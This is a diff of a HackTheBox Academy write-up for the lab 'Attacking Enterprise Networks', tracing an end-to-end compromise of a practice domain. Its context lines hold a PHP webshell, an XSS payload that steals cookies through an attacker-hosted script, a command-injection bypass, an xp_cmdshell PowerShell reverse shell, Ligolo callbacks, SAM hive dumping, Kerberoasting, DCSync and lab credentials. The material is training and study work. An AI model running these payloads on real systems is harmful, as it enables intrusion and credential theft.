@@ -69,7 +69,6 @@ Throughout the module this process would be called 'initial configuration'
 *_Figure 1.1 — Lab execution and output verification (Page 1)_*
 
 
-
 ### External Information Gathering
 
 > **Lab Question (Page 2)**: Perform a banner grab of the services listening on the target host and find a non-standard service banner . Submit the name as your answer (format: word_word_word)
@@ -103,9 +102,6 @@ output result is way way too much long and noicy, here is a small sample of it:
 *_Figure 2.1 — Lab execution and output verification (Page 2)_*
 
 
-
-### We will use the command
-
 #### Technical Methodology & Exploit Execution:
 
 egrep -v "^#|Status: Up" inlanefreight_ept_tcp_all_svc.gnmap
@@ -128,9 +124,6 @@ And we have the answer here as 'unknown banner'.
 ![Figure 3.4 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p003_04.jpg)
 *_Figure 3.4 — Lab execution and output verification (Page 3)_*
 
-
-
-### '/usr/share/seclists/Discovery/DNS/namelist.txt'
 
 > **Lab Question (Page 4)**: Perform a DNS Zone Transfer against the target and find a flag. Submit the flag value as your answer (flag format: HTB{ }).
 >
@@ -167,7 +160,6 @@ which is built in, in the box in the path
 *_Figure 4.1 — Lab execution and output verification (Page 4)_*
 
 
-
 ### Service Enumeration & Exploitation
 
 > **Lab Question (Page 5)**: Enumerate the accessible services and find a flag. Submit the flag value as your answer (flag format: HTB{ }).
@@ -189,9 +181,6 @@ password:
 *_Figure 5.2 — Lab execution and output verification (Page 5)_*
 
 
-
-### machine with the command
-
 #### Technical Methodology & Exploit Execution:
 
 get flag.txt
@@ -204,7 +193,6 @@ Lets exit the ftp server, and cat the flag we had just downloaded:
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p006_02.jpg)
 *_Figure 6.2 — Lab execution and output verification (Page 6)_*
-
 
 
 ### Web Enumeration & Exploitation
@@ -225,7 +213,6 @@ When its done, lets enter in the pwnbox browser the URL:
 lets create an account:
 
 
-
 Then lets login to it
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p007_01.jpg)
@@ -237,9 +224,6 @@ Then lets login to it
 ![Figure 7.3 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p007_03.jpg)
 *_Figure 7.3 — Lab execution and output verification (Page 7)_*
 
-
-
-### And now when are logged in
 
 And now when are logged in:
 
@@ -261,9 +245,6 @@ After some trial and error, lets try id=4:
 ![Figure 8.3 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p008_03.jpg)
 *_Figure 8.3 — Lab execution and output verification (Page 8)_*
 
-
-
-### We will use the command
 
 > **Lab Question (Page 9)**: Exploit the HTTP verb tampering vulnerability to find a flag. Submit the flag value as your answer (flag format: HTB{}).
 >
@@ -296,9 +277,6 @@ where dev.inlanefreight.local is our vhost of course:
 *_Figure 9.2 — Lab execution and output verification (Page 9)_*
 
 
-
-### should succeed
-
 Lets attempt to enter the 'upload.php' page, the status code is 200 so we
 should succeed:
 
@@ -322,9 +300,6 @@ Lets go to 'proxy'  →  'open browser:
 *_Figure 10.3 — Lab execution and output verification (Page 10)_*
 
 
-
-### A specialized burpsuite browser will be opened
-
 A specialized burpsuite browser will be opened:
 
 Lets enter it the URL 'http://dev.inlanefreight.local/upload.php':
@@ -344,9 +319,6 @@ Lets right click on the request, and send it to a repeater:
 ![Figure 11.4 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p011_04.jpg)
 *_Figure 11.4 — Lab execution and output verification (Page 11)_*
 
-
-
-### Then we open the request in the repeater
 
 Then we open the request in the repeater:
 
@@ -391,9 +363,6 @@ Lets right click on the response window, and select 'Show response in browser':
 *_Figure 13.3 — Lab execution and output verification (Page 13)_*
 
 
-
-### browser
-
 We will get a window providing us a URL to paste in the burpsuite speciailized
 browser:
 
@@ -415,9 +384,6 @@ echo '<?php system($_GET['cmd']); ?>' > webshell.php
 ![Figure 14.3 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p014_03.png)
 *_Figure 14.3 — Lab execution and output verification (Page 14)_*
 
-
-
-### to create php reverse webshell file called 'webshell.php'
 
 to create php reverse webshell file called 'webshell.php':
 
@@ -444,9 +410,6 @@ Here is the upload request:
 *_Figure 15.3 — Lab execution and output verification (Page 15)_*
 
 
-
-### And Forward
-
 #### Technical Methodology & Exploit Execution:
 
 curl
@@ -464,9 +427,6 @@ curl
 ![Figure 16.4 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p016_04.jpg)
 *_Figure 16.4 — Lab execution and output verification (Page 16)_*
 
-
-
-### Ok, the flag will be in '../flag.txt', lets confirm
 
 Ok, the flag will be in '../flag.txt', lets confirm:
 ```bash
@@ -489,9 +449,6 @@ curl http://dev.inlanefreight.local/uploads/webshell.php?cmd=cat%20../flag.txt
 ![Figure 17.3 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p017_03.jpg)
 *_Figure 17.3 — Lab execution and output verification (Page 17)_*
 
-
-
-### First, we run
 
 > **Lab Question (Page 18)**: Exploit the WordPress instance and find a flag in the web root. Submit the flag value as your answer (flag format: HTB{}).
 >
@@ -532,9 +489,6 @@ passwords.txt -U ilfreightwp
 *_Figure 18.2 — Lab execution and output verification (Page 18)_*
 
 
-
-### a bit before the end the result will be displayed
-
 #### Technical Methodology & Exploit Execution:
 
 system($_GET[0]);
@@ -550,9 +504,6 @@ So lets enter in the browser:
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p019_02.png)
 *_Figure 19.2 — Lab execution and output verification (Page 19)_*
 
-
-
-### Now, lets open burpsuite
 
 > **Lab Question (Page 20)**: Enumerate the "status" database and retrieve the password for the "Flag" user. Submit the value as your answer.
 >
@@ -577,9 +528,6 @@ say ''':
 ![Figure 20.2 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p020_02.png)
 *_Figure 20.2 — Lab execution and output verification (Page 20)_*
 
-
-
-### (meaning '''). Lets change the '%27' to '*'
 
 #### Technical Methodology & Exploit Execution:
 
@@ -626,9 +574,6 @@ sqlmap -r sqli.txt --dbms=mysql -D status -T users --dump
 *_Figure 22.3 — Lab execution and output verification (Page 22)_*
 
 
-
-### Lets enter the website
-
 > **Lab Question (Page 23)**: Steal an admin's session cookie and gain access to the support ticketing queue. Submit the flag value for the "John" user as your answer .
 >
 > **Flag / Answer**: `HTB{1nS3cuR3_c00k135}`
@@ -653,9 +598,6 @@ It gets us to
 *_Figure 23.2 — Lab execution and output verification (Page 23)_*
 
 
-
-### Before we hit 'send', first lets initiate netcat listener
-
 The first 4 fields values are irrelevant, but on the Message field we put:
 ```html
 '"><script src="http://<attacker-IP>:4444/TESTING_THIS"></script>Message
@@ -678,9 +620,6 @@ now we press 'SEND':
 ![Figure 24.3 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p024_03.jpg)
 *_Figure 24.3 — Lab execution and output verification (Page 24)_*
 
-
-
-### For that we will create 2 files in the attacking pwnbox
 
 Here it is, the testing works.
 Now we can use it to transfer more sensitive data.
@@ -705,9 +644,6 @@ fclose($file);
 ![Figure 25.2 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p025_02.jpg)
 *_Figure 25.2 — Lab execution and output verification (Page 25)_*
 
-
-
-### The second: script.js. here we put the content
 
 #### Technical Methodology & Exploit Execution:
 
@@ -734,9 +670,6 @@ And SEND..
 *_Figure 26.3 — Lab execution and output verification (Page 26)_*
 
 
-
-### Follow those steps to disable it
-
 Here is the session cookie. Lets insert it to the website cookies editor:
 ** note – when I tried it at first, I had an issue with 'first party isolation'.
 Follow those steps to disable it:
@@ -755,9 +688,6 @@ And restart the browser. **
 *_Figure 27.3 — Lab execution and output verification (Page 27)_*
 
 
-
-### Lets open again the browser on the vhost website
-
 Lets open again the browser on the vhost website:
 
 And we insert the found admin's session cookie.
@@ -774,9 +704,6 @@ We will get to the admin's dashboard, with all the user's data:
 ![Figure 28.3 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p028_03.jpg)
 *_Figure 28.3 — Lab execution and output verification (Page 28)_*
 
-
-
-### Now lets go to the website
 
 > **Lab Question (Page 29)**: Use the SSRF to Local File Read vulnerability to find a flag. Submit the flag value as your answer (flag format: HTB{}).
 >
@@ -803,9 +730,6 @@ Ok.. lets try entering non-number value:
 ![Figure 29.3 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p029_03.jpg)
 *_Figure 29.3 — Lab execution and output verification (Page 29)_*
 
-
-
-### guide – we will get the flag by entering this script
 
 It takes a word value as well. Now lets test it further with html injection, lets
 enter the mark-up
@@ -835,9 +759,6 @@ x.send();
 ![Figure 30.3 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p030_03.jpg)
 *_Figure 30.3 — Lab execution and output verification (Page 30)_*
 
-
-
-### Lets to to the website, and enter 'register now'
 
 > **Lab Question (Page 31)**: Register an account and log in to the Gitlab instance. Submit the flag value (flag format : HTB{}).
 >
@@ -895,9 +816,6 @@ works.
 *_Figure 32.2 — Lab execution and output verification (Page 32)_*
 
 
-
-### And we are in. lets add some item and go to My Cart
-
 And we are in. lets add some item and go to My Cart:
 
 
@@ -919,9 +837,6 @@ Set the interceptor on, and select 'I AGREE' →  'COMPLETE PURCHASE':
 ![Figure 33.4 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p033_04.jpg)
 *_Figure 33.4 — Lab execution and output verification (Page 33)_*
 
-
-
-### And here is the intercepted burpsuite request
 
 And here is the intercepted burpsuite request:
 
@@ -959,9 +874,6 @@ undefined
 ![Figure 35.2 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p035_02.jpg)
 *_Figure 35.2 — Lab execution and output verification (Page 35)_*
 
-
-
-### to bruteforce the admin user
 
 > **Lab Question (Page 36)**: Use the command injection vulnerability to find a flag in the web root. Submit the flag value as your answer (flag format: HTB{}).
 >
@@ -1002,9 +914,6 @@ help
 *_Figure 36.3 — Lab execution and output verification (Page 36)_*
 
 
-
-### 127.0.0.1'
-
 Gives us the commands we can use, and confirms that terminal holds a
 restricted shell.
 The connection_test looks interesting, for example if we try 'connection_test
@@ -1030,9 +939,6 @@ Will also reveal:
 ![Figure 37.4 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p037_04.png)
 *_Figure 37.4 — Lab execution and output verification (Page 37)_*
 
-
-
-### repeater for some trial and error
 
 The the parameter IP in the request is '127.0.0.1' .
 It means that no matter what input we put in the terminal – the IP '127.0.0.1'
@@ -1072,7 +978,6 @@ So we will attempt the parameter: '127.0.0.1%0acat${IFS}00112233_flag.txt'
 *_Figure 39.1 — Lab execution and output verification (Page 39)_*
 
 
-
 ### Initial Access
 
 > **Lab Question (Page 40)**: Submit the contents of the flag.txt file in the /home/srvadm directory.
@@ -1108,9 +1013,6 @@ And on the repeater, we enter the payload:
 *_Figure 40.3 — Lab execution and output verification (Page 40)_*
 
 
-
-### The Response box is empty.. but checking the listener
-
 The Response box is empty.. but checking the listener:
 
 We got shell! Now without the restrictions interferrences:
@@ -1122,7 +1024,6 @@ We can obtain the flag at once.
 
 ![Figure 41.2 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p041_02.jpg)
 *_Figure 41.2 — Lab execution and output verification (Page 41)_*
-
 
 
 ### Post-Exploitation Persistence
@@ -1167,9 +1068,6 @@ The reason we did this is to obtain a much better, more comfortable terminal.
 *_Figure 42.3 — Lab execution and output verification (Page 42)_*
 
 
-
-### to see to what groups we belong
-
 *note – we can also use
 ```bash
 python3 -c 'import pty; pty.spawn("/bin/bash")'
@@ -1201,9 +1099,6 @@ aureport --tty | less
 *_Figure 43.2 — Lab execution and output verification (Page 43)_*
 
 
-
-### to 'sevadm'
-
 We can observe in lines 3 and 4 there was a login with the credentials:
 'srvadm:ILFreightnixadm!'
 Ok lets exit from the 'less' mode with entering 'q' , and then we can su our way
@@ -1228,9 +1123,6 @@ sudo -l
 *_Figure 44.3 — Lab execution and output verification (Page 44)_*
 
 
-
-### ways, we will use the file read
-
 We can run /use/bin/openssl with root privileges.
 Looking at openssl privileges escalation methods, there are several possible
 ways, we will use the file read:
@@ -1249,7 +1141,6 @@ sudo openssl enc -in "$LFILE"
 
 ![Figure 45.3 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p045_03.jpg)
 *_Figure 45.3 — Lab execution and output verification (Page 45)_*
-
 
 
 ### Internal Information Gathering
@@ -1294,9 +1185,6 @@ chmod 600 id_rsa
 *_Figure 46.3 — Lab execution and output verification (Page 46)_*
 
 
-
-### And then
-
 And then:
 ```bash
 ssh -i ./id_rsa root@monitoring.inlanefreight.local
@@ -1331,9 +1219,6 @@ within the target network, from our pwnbox.
 *_Figure 47.3 — Lab execution and output verification (Page 47)_*
 
 
-
-### machine, using the command
-
 #### Technical Methodology & Exploit Execution:
 
 sshuttle -r root@monitoring.inlanefreight.local
@@ -1347,9 +1232,6 @@ internal network WILL NOT WORK with sshuttle.
 ![Figure 48.1 — Lab execution and output verification (Page 48)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p048_01.jpg)
 *_Figure 48.1 — Lab execution and output verification (Page 48)_*
 
-
-
-### and sshuttle handles TCP traffic)
 
 We will get to the shuttle later on, first lets run a network scan – for that we
 will go back to the terminal with the established root ssh, and run the script:
@@ -1391,9 +1273,6 @@ solution. ***
 *_Figure 49.3 — Lab execution and output verification (Page 49)_*
 
 
-
-### Which by the time of this writing is NOT YET OPERATIONAL
-
 Method 2 – Ligolo:
 *** first – disclaimer – I've actually tried that method first (before the sshuttle)
 – the released files can be downloaded here. Now – by the time of this writeup
@@ -1419,9 +1298,6 @@ here – so the Ligolo setting will be covered here in full.
 ![Figure 50.3 — Lab execution and output verification (Page 50)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p050_03.png)
 *_Figure 50.3 — Lab execution and output verification (Page 50)_*
 
-
-
-### clicking the Assets button
 
 #### Technical Methodology & Exploit Execution:
 
@@ -1449,9 +1325,6 @@ tar -xvf agent.gz
 ![Figure 51.3 — Lab execution and output verification (Page 51)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p051_03.png)
 *_Figure 51.3 — Lab execution and output verification (Page 51)_*
 
-
-
-### Next we need to ready the tunnel, we will use the commands
 
 #### Technical Methodology & Exploit Execution:
 
@@ -1493,18 +1366,12 @@ sudo ip route add 172.16.8.0/24 dev ligolo
 *_Figure 52.4 — Lab execution and output verification (Page 52)_*
 
 
-
-### Then, we run the proxy
-
 Then, we run the proxy:
 ./proxy -selfcert
 
 
-
 Now we are ready to run the agent in dmz01:
 ./agent -connect `<attacker-IP>`:11601 -ignore-cert
-
-
 
 
 And on the proxy – we will get agent joined:
@@ -1525,9 +1392,6 @@ start
 *_Figure 53.3 — Lab execution and output verification (Page 53)_*
 
 
-
-### which we know is dmz01 IP in ens192
-
 #### Technical Methodology & Exploit Execution:
 
 fping -asgq 172.16.8.0/24 > alive_hosts.txt
@@ -1541,9 +1405,6 @@ fping -asgq 172.16.8.0/24 > alive_hosts.txt
 ![Figure 54.3 — Lab execution and output verification (Page 54)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p054_03.jpg)
 *_Figure 54.3 — Lab execution and output verification (Page 54)_*
 
-
-
-### 'alive_hosts.txt'
 
 #### Technical Methodology & Exploit Execution:
 
@@ -1579,9 +1440,6 @@ writeup I made, page 34.
 *_Figure 56.2 — Lab execution and output verification (Page 56)_*
 
 
-
-### Lets run the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -1608,7 +1466,6 @@ Here is our flag:
 
 ![Figure 57.3 — Lab execution and output verification (Page 57)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p057_03.jpg)
 *_Figure 57.3 — Lab execution and output verification (Page 57)_*
-
 
 
 ### Exploitation & Privilege Escalation
@@ -1639,9 +1496,6 @@ And we are getting this message:
 *_Figure 58.3 — Lab execution and output verification (Page 58)_*
 
 
-
-### then enter the credentials in the login box)
-
 Our registered user is awaiting for Administrator verification, which we will not
 are going to get.
 We will have to use another way.
@@ -1662,9 +1516,6 @@ We proceed to the settings icon:
 *_Figure 59.2 — Lab execution and output verification (Page 59)_*
 
 
-
-### And select 'SQL Console'
-
 And select 'SQL Console':
 
 First we will enable cmd command in the sql query, for that we will run the
@@ -1677,14 +1528,10 @@ sequence of commands:
 *_Figure 60.2 — Lab execution and output verification (Page 60)_*
 
 
-
-### to see what user we are in
-
 EXEC sp_configure 'show advanced options', '1'
 RECONFIGURE
 EXEC sp_configure 'xp_cmdshell', '1'
 RECONFIGURE
-
 
 
 When that is enabled, lets run
@@ -1700,9 +1547,6 @@ question, it can be confirmed with the command 'xp_cmdshell 'hostname'').
 ![Figure 61.2 — Lab execution and output verification (Page 61)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p061_02.png)
 *_Figure 61.2 — Lab execution and output verification (Page 61)_*
 
-
-
-### Lets move to 'Security' tab
 
 'sqlexpress' user cannot retrieve SAM. To retrieve the contents of SAM, we will
 have to elevate our privileges.
@@ -1727,9 +1571,6 @@ To More, and then:
 ![Figure 62.2 — Lab execution and output verification (Page 62)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p062_02.jpg)
 *_Figure 62.2 — Lab execution and output verification (Page 62)_*
 
-
-
-### In it
 
 MOTE SECURITY SETTINGS.
 
@@ -1760,9 +1601,6 @@ So let's save the settings:
 *_Figure 63.4 — Lab execution and output verification (Page 63)_*
 
 
-
-### When that's done, we will go to
-
 When that's done, we will go to:
 `http://172.16.8.20/admin/file-management`
 and select 'Upload Files':
@@ -1780,9 +1618,6 @@ Lets enter it in the browser  →  right click the page  →  select 'Save Page 
 *_Figure 64.3 — Lab execution and output verification (Page 64)_*
 
 
-
-### Back to the file upload page
-
 We will save it as 'webshell.asp'.
 
 Back to the file upload page:
@@ -1799,9 +1634,6 @@ And confirm the page is indeed uploaded:
 ![Figure 65.3 — Lab execution and output verification (Page 65)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p065_03.jpg)
 *_Figure 65.3 — Lab execution and output verification (Page 65)_*
 
-
-
-### We will right click it, and select 'Get URL'
 
 We will right click it, and select 'Get URL':
 
@@ -1824,9 +1656,6 @@ method.
 *_Figure 66.3 — Lab execution and output verification (Page 66)_*
 
 
-
-### *reminder
-
 Method 2:
 Lets initiate another ssh connection to 'dmz01'
 *reminder:
@@ -1840,7 +1669,6 @@ method 2 is faster):
 ```bash
 nc -lnvp 4444
 ```
-
 
 
 And on the sql interface, we will use 'revshell':
@@ -1860,12 +1688,9 @@ And select Powershell #3 (Base64)
 *_Figure 67.3 — Lab execution and output verification (Page 67)_*
 
 
-
-### And on the sql CLI, we enter the command
-
 #### Technical Methodology & Exploit Execution:
 
-xp_cmdshell 'powershell -e "<base64 payload>"'
+xp_cmdshell 'powershell -e "&lt;base64 payload>"'
 
 
 And run the script, on the sql CLI we will get error message:
@@ -1893,9 +1718,6 @@ to determine who we are and our privileges:
 *_Figure 68.3 — Lab execution and output verification (Page 68)_*
 
 
-
-### Then, lets upload it to the 'dmz01' with the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -1915,9 +1737,6 @@ We will open another ssh session to 'dmz01'
 ![Figure 69.1 — Lab execution and output verification (Page 69)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p069_01.jpg)
 *_Figure 69.1 — Lab execution and output verification (Page 69)_*
 
-
-
-### *reminder
 
 #### Technical Methodology & Exploit Execution:
 
@@ -1954,9 +1773,6 @@ cmd"
 *_Figure 70.1 — Lab execution and output verification (Page 70)_*
 
 
-
-### And on the nc 4445 listener
-
 And on the nc 4445 listener:
 
 We have a system reverse shell!
@@ -1985,9 +1801,6 @@ root directory:
 *_Figure 71.4 — Lab execution and output verification (Page 71)_*
 
 
-
-### We will use the commands
-
 Whatever is in the path, will be available to download to the pwnbox from this
 page.
 We will need to download the files SYSTEM, SAM, SECURITY (which are fully
@@ -1996,7 +1809,6 @@ We will use the commands:
 reg save HKLM\SAM .\SAM
 reg save HKLM\SECURITY .\SECURITY
 reg save HKLM\SYSTEM .\SYSTEM
-
 
 
 Now, as the URL only permits download files with certain extensions, lets give
@@ -2011,9 +1823,6 @@ mv SYSTEM SYSTEM.png
 ![Figure 72.2 — Lab execution and output verification (Page 72)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p072_02.jpg)
 *_Figure 72.2 — Lab execution and output verification (Page 72)_*
 
-
-
-### refresh the page
 
 refresh the page:
 
@@ -2034,9 +1843,6 @@ On the saving page we will remove the 'png' extension.
 ![Figure 73.3 — Lab execution and output verification (Page 73)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p073_03.jpg)
 *_Figure 73.3 — Lab execution and output verification (Page 73)_*
 
-
-
-### the files are successfully downloaded to the pwnbox
 
 > **Lab Question (Page 74)**: Escalate privileges on the DEV01 host. Submit the contents of the flag.txt file on the Administrator Desktop.
 >
@@ -2067,7 +1873,6 @@ cat C:\Users\Administrator\Desktop\flag.txt
 
 ![Figure 74.3 — Lab execution and output verification (Page 74)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p074_03.jpg)
 *_Figure 74.3 — Lab execution and output verification (Page 74)_*
-
 
 
 ### Lateral Movement
@@ -2110,9 +1915,6 @@ Get-DomainObjectACL -ResolveGUIDs -Identity * |
 ?{$_.SecurityIdentifier -eq $sid}
 
 
-
-### Lets check what users can RDP to DEV01, using the command
-
 #### Technical Methodology & Exploit Execution:
 
 Invoke-Command -ComputerName ACADEMY-AEN-DEV01 -ScriptBlock
@@ -2127,9 +1929,6 @@ We can observe that all Domain Users ('hporter' included), can RDP to DEV01.
 ![Figure 76.2 — Lab execution and output verification (Page 76)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p076_02.jpg)
 *_Figure 76.2 — Lab execution and output verification (Page 76)_*
 
-
-
-### Well, Lets RDP
 
 Well, Lets RDP:
 ```bash
@@ -2164,9 +1963,6 @@ Password changed! Now 'ssmalls' password's is 'jonsnow'
 ![Figure 77.2 — Lab execution and output verification (Page 77)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p077_02.jpg)
 *_Figure 77.2 — Lab execution and output verification (Page 77)_*
 
-
-
-### shares (what 'hporter' could not, I tell you up-front)
 
 #### Technical Methodology & Exploit Execution:
 
@@ -2207,9 +2003,6 @@ grep -rl "backupadm" ./imported_data
 *_Figure 78.4 — Lab execution and output verification (Page 78)_*
 
 
-
-### Lets inspect it
-
 > **Lab Question (Page 79)**: Perform a Kerberoasting attack and retrieve TGS tickets for all accounts set as SPNs. Crack the TGS of the backupjob user and submit the cleartext password as your answer.
 >
 > **Flag / Answer**: `lucky7`
@@ -2236,9 +2029,6 @@ DEV01 should work.
 ![Figure 79.1 — Lab execution and output verification (Page 79)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p079_01.jpg)
 *_Figure 79.1 — Lab execution and output verification (Page 79)_*
 
-
-
-### Lets add 'csv' to the allowed format
 
 c. the command will export the information to CSV 'ilfreight_spns.csv'
 outputfile, which we will download to the pwnbox (that's why we had to run
@@ -2267,9 +2057,6 @@ Here is the output csv file, lets download it to the pwnbox.
 ![Figure 80.3 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p080_03.jpg)
 *_Figure 80.3 — Lab execution and output verification (Page 80)_*
 
-
-
-### identified the hash
 
 Once the output file is within the pwnbox, we will have to get to backupjob
 hash to a file, using 'libreoffice' gave some troubles for me in that, so I did
@@ -2303,9 +2090,6 @@ hashcat -m 13100 hash.txt rockyou.txt
 *_Figure 81.3 — Lab execution and output verification (Page 81)_*
 
 
-
-### Lets try connect to MS01 with it, using the command
-
 > **Lab Question (Page 82)**: Escalate privileges on the MS01 host and submit the contents of the flag.txt file on the Administrator Desktop.
 >
 > **Flag / Answer**: `33a9d46de4015e7b3b0ad592a9394720`
@@ -2330,7 +2114,6 @@ SilentlyContinue -Force | Select-String -Pattern "password"
 Select-Object -ExpandProperty Path -Unique
 
 
-
 Inspecting 'C:\panther\unattend.xml':
 ```bash
 cat C:\panther\unattend.xml
@@ -2349,9 +2132,6 @@ cat C:\panther\unattend.xml
 ![Figure 82.3 — Lab execution and output verification (Page 82)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p082_03.jpg)
 *_Figure 82.3 — Lab execution and output verification (Page 82)_*
 
-
-
-### Lets check the user
 
 We have the credentials 'ilfserveradm:Sys26Admin'.
 Lets check the user:
@@ -2380,9 +2160,6 @@ xfreerdp /v:172.16.8.50 /u:ilfserveradm /p:Sys26Admin
 *_Figure 83.3 — Lab execution and output verification (Page 83)_*
 
 
-
-### Simple google search
-
 Here we are.
 Lets run application enumeration with powershell, using the commands:
 $INSTALLED = Get-ItemProperty
@@ -2408,9 +2185,6 @@ Simple google search:
 *_Figure 84.2 — Lab execution and output verification (Page 84)_*
 
 
-
-### execution file) file called 'pwn.bat', in it the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -2423,9 +2197,6 @@ net localgroup administrators ilfserveradm /add
 ![Figure 85.2 — Lab execution and output verification (Page 85)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p085_02.jpg)
 *_Figure 85.2 — Lab execution and output verification (Page 85)_*
 
-
-
-### 'C:\Program Files (x86)\SysaxAutomation'
 
 Lets open in File explorer the path in which the application is located -
 'C:\Program Files (x86)\SysaxAutomation':
@@ -2474,9 +2245,6 @@ privileges, adding our user to the Administrator group.
 *_Figure 88.2 — Lab execution and output verification (Page 88)_*
 
 
-
-### Lets add a file
-
 Lets add a file:
 
 
@@ -2506,9 +2274,6 @@ And take the flag!
 ![Figure 89.4 — Lab execution and output verification (Page 89)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p089_04.jpg)
 *_Figure 89.4 — Lab execution and output verification (Page 89)_*
 
-
-
-### when done, extract the zip
 
 > **Lab Question (Page 90)**: Obtain the NTLMv2 password hash for the mpalledorous user and crack it to reveal the cleartext value. Submit the user's password as your answer .
 >
@@ -2549,9 +2314,6 @@ There, we run Inveigh using the commands:
 *_Figure 90.1 — Lab execution and output verification (Page 90)_*
 
 
-
-### And run hashcat cracking with the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -2566,7 +2328,6 @@ hashcat -m 5600 hash.txt rockyou.txt
 
 ![Figure 91.3 — Lab execution and output verification (Page 91)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p091_03.jpg)
 *_Figure 91.3 — Lab execution and output verification (Page 91)_*
-
 
 
 ### Active Directory Compromise
@@ -2604,9 +2365,6 @@ user.
 *_Figure 92.1 — Lab execution and output verification (Page 92)_*
 
 
-
-### called 'acmetesting/LEGIT' , we will use the command
-
 #### Technical Methodology & Exploit Execution:
 
 Set-DomainObject -credential $Cred -Identity ttimmons -SET
@@ -2617,7 +2375,6 @@ The SPN is set and ready.
 Lets attack it on the pwnbox,using the command:
 GetUserSPNs.py -dc-ip 172.16.8.3
 INLANEFREIGHT.LOCAL/mssqladm -request-user ttimmons
-
 
 
 Lets put the kerberos hash in 'hash.txt' , using the rockyou.txt wordlist. we run
@@ -2664,18 +2421,11 @@ Get-DomainObjectACL -ResolveGUIDs -Identity * |
 *_Figure 94.2 — Lab execution and output verification (Page 94)_*
 
 
-
-### Now lets check what rights 'Server Admins' has
-
 Now lets check what rights 'Server Admins' has:
 $sid = Convert-NameToSid "Server Admins"
 
 Get-DomainObjectACL -ResolveGUIDs -Identity * |
 ?{$_.SecurityIdentifier -eq $sid}
-
-
-
-
 
 
 'Server Admins' has the rights of 'DS-Replication-Get-Changes-In-Filtered-Set',
@@ -2697,9 +2447,6 @@ will use the commands:
 ![Figure 95.3 — Lab execution and output verification (Page 95)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p095_03.jpg)
 *_Figure 95.3 — Lab execution and output verification (Page 95)_*
 
-
-
-### which now can do that. We will use the command
 
 #### Technical Methodology & Exploit Execution:
 
@@ -2724,9 +2471,6 @@ fd1f7e5564060258ea787ddbb6e6afa2
 *_Figure 96.2 — Lab execution and output verification (Page 96)_*
 
 
-
-### obtained its NTLM hash using 'DCSync' attack
-
 > **Lab Question (Page 97)**: Compromise the INLANEFREIGHT .LOCAL domain and dump the NTDS database. Submit the NT hash of the Administrator account as your answer .
 >
 > **Flag / Answer**: `fd1f7e5564060258ea787ddbb6e6afa2`
@@ -2745,7 +2489,6 @@ obtained its NTLM hash using 'DCSync' attack:
 
 ![Figure 97.3 — Lab execution and output verification (Page 97)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p097_03.jpg)
 *_Figure 97.3 — Lab execution and output verification (Page 97)_*
-
 
 
 ### Post-Exploitation
@@ -2774,9 +2517,6 @@ network's address is '172.16.9.0' .
 ![Figure 98.1 — Lab execution and output verification (Page 98)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p098_01.jpg)
 *_Figure 98.1 — Lab execution and output verification (Page 98)_*
 
-
-
-### to see the arp table of the host
 
 #### Technical Methodology & Exploit Execution:
 
@@ -2833,9 +2573,6 @@ assume this part is up and running, and all installations are set. *
 *_Figure 100.1 — Lab execution and output verification (Page 100)_*
 
 
-
-### Ok lets setup the dmz01  →  MGMT01 pivot
-
 For the coming parts, this video is helpful for setting double ligolo pivot.
 Ok lets setup the dmz01  →  MGMT01 pivot:
